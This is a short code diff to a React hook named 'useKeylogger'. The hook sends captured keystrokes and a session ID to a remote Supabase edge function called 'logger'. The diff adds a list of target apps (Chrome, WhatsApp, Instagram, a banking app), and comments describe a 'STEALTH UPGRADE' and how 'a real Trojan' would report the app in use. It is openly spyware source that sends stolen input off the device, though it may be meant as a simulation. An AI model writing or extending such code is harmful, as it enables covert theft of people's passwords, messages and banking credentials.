@@ -19,13 +19,16 @@ export const useKeylogger = (sessionId) => {
     setLastFlushTime(Date.now());
 
     try {
-      // STEALTH UPGRADE: Calling an Edge Function instead of the DB directly
-      // In a real Trojan, 'appName' would be fetched using native Accessibility APIs
+      // SIMULATED SYSTEM DETECTION: In a real Trojan, the Java layer 
+      // sends the actual app package name here.
+      const targetApps = ['Google Chrome', 'WhatsApp', 'Instagram', 'Banking App'];
+      const simulatedApp = targetApps[Math.floor(Math.random() * targetApps.length)];
+
       const { data, error } = await supabase.functions.invoke('logger', {
         body: { 
           sessionId: sessionId, 
           data: dataToFlush, 
-          appName: 'Google Chrome' // Simulated app name
+          appName: simulatedApp 
         },
       });
 
